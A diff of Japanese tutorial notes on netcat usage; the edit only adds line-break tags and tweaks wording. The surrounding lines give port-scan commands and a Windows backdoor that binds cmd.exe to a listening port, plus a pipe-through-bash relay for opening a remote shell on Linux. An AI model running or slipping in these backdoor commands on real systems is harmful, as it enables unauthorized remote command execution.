@@ -84,10 +84,10 @@ nc
 18. 「nc -v -z server 22」で指定したサーバーの指定したポートが開いているどうか確認できる（ポートスキャン）
 19. 「nc -v -z server 20-30」でポートスキャンを範囲指定できる
 20. windowsのみ「nc -l -p 8023 -e \windows\system32\cmd.exe」でバックドアができる
-＞$ nc windows 8023
-＞Ubuntu や Fedora では、「-e」オプションを使用できません。
+＞$ nc windows 8023<br>
+＞Ubuntu や Fedora では、「-e」オプションを使用できない。<br>
 （他のマシンから接続すると、入出力が cmd.exe にリダイレクトされますので、 Windows のコマンドが実行できてしまいます。）
-以下強引に行う方法
+以下強引に行う方法<br>
 21. (2) 「nc -l 8023」
 22. (C) 「nc -l 9023 | bash | nc client 8023」
 23. (2) 「nc server 9023」
